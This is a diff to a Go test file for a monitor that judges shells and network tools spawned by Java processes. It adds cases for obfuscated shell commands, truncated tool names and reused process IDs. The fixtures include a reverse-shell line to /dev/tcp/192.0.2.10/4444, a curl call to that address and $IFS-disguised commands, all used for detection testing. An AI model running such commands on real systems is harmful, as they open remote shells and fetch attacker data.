@@ -19,11 +19,12 @@ import (
 // javaProc is one process in a fake /proc. A nil argv reads as an empty
 // command line, which is what a zombie leaves.
 type javaProc struct {
-	exe  string
-	uid  int
-	ppid int
-	comm string
-	argv []string
+	exeErr error
+	exe    string
+	uid    int
+	ppid   int
+	comm   string
+	argv   []string
 }
 
 type javaProcFS struct {
@@ -85,6 +86,9 @@ func (f *javaProcFS) ReadFile(name string) ([]byte, error) {
 
 func (f *javaProcFS) Readlink(name string) (string, error) {
 	_, p, ok := f.lookup(name)
+	if p.exeErr != nil {
+		return "", p.exeErr
+	}
 	if !ok || filepath.Base(name) != "exe" || p.exe == "" {
 		return "", os.ErrNotExist
 	}
@@ -186,6 +190,28 @@ func TestJavaChildVerdict(t *testing.T) {
 		class   string
 		reason  string
 	}{
+		{"/bin/sh", []string{"sh", "-c", "cat <<'DOC'\ncurl --version\nDOC"}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", "cat <<DOC\ncurl --version\nDOC\nwget --version"}, alert.High, "tool:wget", "command runs wget"},
+		{"/bin/sh", []string{"sh", "-c", "cat <<DOC\n$(curl --version)\nDOC"}, alert.High, "tool:curl", "command runs curl"},
+		{"/bin/sh", []string{"sh", "-c", "sh <<'DOC'\nid\nDOC"}, alert.High, "payload", javaReadsInput},
+		{"/bin/sh", []string{"sh", "-c", `LANG="C" curl --version`}, alert.High, "tool:curl", "command runs curl"},
+		{"/bin/sh", []string{"sh", "-c", `eval 'curl --version'`}, alert.High, "tool:curl", "command runs curl"},
+		{"/bin/sh", []string{"sh", "-c", `cat${IFS:- }./input`}, alert.High, "payload", "disguised command ($IFS)"},
+		{"/bin/sh", []string{"sh", "-c", "bash < ./setup.sh"}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", "printf ready | bash<./setup.sh"}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", "echo $a$IFS$b"}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", "$a$IFS$b"}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", `printf '%s' 'literal | bash' # status; curl`}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", `echo 'cat${IFS}/tmp' "$(curl --version)"`}, alert.High, "tool:curl", "command runs curl"},
+		{"/bin/sh", []string{"sh", "-c", `sh -c 'echo ok' curl`}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", `echo ok # build; wget`}, alert.Warning, "shell", ""},
+		{"/bin/bash", []string{"bash", "--version"}, alert.Warning, "shell", ""},
+		{"/bin/bash", []string{"bash", "-i", "./setup.sh"}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", ""}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", "echo ok", "/dev/tcp/example"}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", "printf '%s' gsocket"}, alert.Warning, "shell", ""},
+		{"/bin/bash", []string{"bash", "-c", `echo '{curl,wget}'`}, alert.Warning, "shell", ""},
+		{"/bin/sh", []string{"sh", "-c", "curl>/dev/null"}, alert.High, "tool:curl", "command runs curl"},
 		{"/bin/sh", []string{"sh", "-c", "id"}, alert.Warning, "shell", ""},
 		{"/bin/sh", nil, alert.Warning, "shell", ""},
 		{"/bin/bash", []string{"bash", "-c", "bash -i >& /dev/tcp/192.0.2.10/4444 0>&1"}, alert.High, "payload", "network redirect /dev/tcp"},
@@ -378,6 +404,8 @@ func TestInspectJavaChild(t *testing.T) {
 			4000: {exe: "/opt/app/bin/java-launcher", uid: 1001, ppid: 1, comm: "java-launcher"},
 			4100: shellChild,
 		}, start: shellStart},
+		{name: "unreadable live parent", procs: map[int]javaProc{4000: {exeErr: os.ErrPermission}, 4100: shellChild},
+			start: shellStart, cached: testJVMExe},
 		{name: "parent gone, cached JVM", procs: map[int]javaProc{4100: shellChild}, start: shellStart, cache: true, cached: "/usr/bin/java",
 			want: &want{sev: alert.Warning, key: "uid:1001:shell", contains: []string{"exe: /usr/bin/java"}, lookups: 1}},
 		{name: "parent gone, cached upgraded JVM", procs: map[int]javaProc{4100: shellChild}, start: shellStart, cache: true, cached: "/usr/bin/java (deleted)",
@@ -393,6 +421,15 @@ func TestInspectJavaChild(t *testing.T) {
 		{name: "init parent", procs: javaTestProcs(shellChild), start: JavaChildStart{PID: 4100, PPID: 1, UID: 1001, Program: "/bin/sh", Comm: "sh"}},
 		{name: "not a candidate", procs: javaTestProcs(javaProc{exe: "/usr/bin/git", uid: 1001, ppid: 4000, comm: "git", argv: []string{"git", "fetch"}}),
 			start: JavaChildStart{PID: 4100, PPID: 4000, UID: 1001, Program: "/usr/bin/git", Comm: "git"}},
+		{name: "cut network tool name", procs: javaTestProcs(javaProc{exe: "/usr/bin/inetutils-telnet", uid: 1001, ppid: 4000, comm: "inetutils-telne", argv: []string{"telnet"}}),
+			start: JavaChildStart{PID: 4100, PPID: 4000, UID: 1001, Program: "inetutils-telne", Comm: "inetutils-telne"},
+			want:  &want{sev: alert.High, key: "uid:1001:tool:telnet", contains: []string{"program: /usr/bin/inetutils-telnet"}}},
+		{name: "cut unrelated tool name", procs: javaTestProcs(javaProc{exe: "/usr/bin/inetutils-telnetd", uid: 1001, ppid: 4000, comm: "inetutils-telne", argv: []string{"telnetd"}}),
+			start: JavaChildStart{PID: 4100, PPID: 4000, UID: 1001, Program: "inetutils-telne", Comm: "inetutils-telne"}},
+		{name: "cut tool name with reused PID", procs: javaTestProcs(javaProc{exe: "/usr/bin/inetutils-telnet", uid: 1002, ppid: 4000, comm: "inetutils-telne", argv: []string{"telnet"}}),
+			start: JavaChildStart{PID: 4100, PPID: 4000, UID: 1001, Program: "inetutils-telne", Comm: "inetutils-telne"}},
+		{name: "PID reused by another account", procs: javaTestProcs(javaProc{exe: "/bin/sh", uid: 1002, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "echo other-account"}}),
+			start: shellStart, want: &want{sev: alert.Warning, key: "uid:1001:shell", contains: []string{"cmdline: not captured"}, excludes: []string{"other-account"}}},
 		{name: "child exec'd again", procs: javaTestProcs(javaProc{exe: "/usr/bin/curl", uid: 1001, ppid: 4000, comm: "curl", argv: []string{"curl", "http://192.0.2.10/x"}}),
 			start: shellStart, want: &want{sev: alert.Warning, key: "uid:1001:shell", contains: []string{"cmdline: not captured"}, excludes: []string{"192.0.2.10"}}},
 		{name: "tool, child gone", procs: javaTestProcs(javaProc{}), start: JavaChildStart{PID: 4100, PPID: 4000, UID: 1001, Program: "/usr/bin/curl", Comm: "curl", Thread: testJVMThread},
@@ -542,13 +579,13 @@ func TestJavaSpawnedShellFindingStampsOwner(t *testing.T) {
 	for uid, owner := range map[int]string{1001: "alice", 1002: "bob", 65534: "", 4242: ""} {
 		withJavaProcs(t, map[int]javaProc{
 			4000: {exe: testJVMExe, uid: uid, ppid: 1, comm: "java"},
-			4100: {exe: "/usr/bin/dash", uid: uid, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "id"}},
+			4100: {exe: "/usr/bin/dash", uid: uid, ppid: 4000, comm: "sh", argv: []string{"sh", "-c", "cd " + filepath.Join(root, "alice", "project")}},
 		})
 		f := InspectJavaChild(JavaChildStart{PID: 4100, PPID: 4000, UID: uid, Program: "/bin/sh", Comm: "sh"}, nil)
 		if f == nil {
 			t.Fatalf("uid %d: no finding", uid)
 		}
-		if f.TenantID != owner || extractAccountFromFinding(*f) != owner {
+		if f.TenantID != owner || f.Process.Account != owner || extractAccountFromFinding(*f) != owner {
 			t.Errorf("uid %d: tenant %q, correlation owner %q, want %q", uid, f.TenantID, extractAccountFromFinding(*f), owner)
 		}
 	}
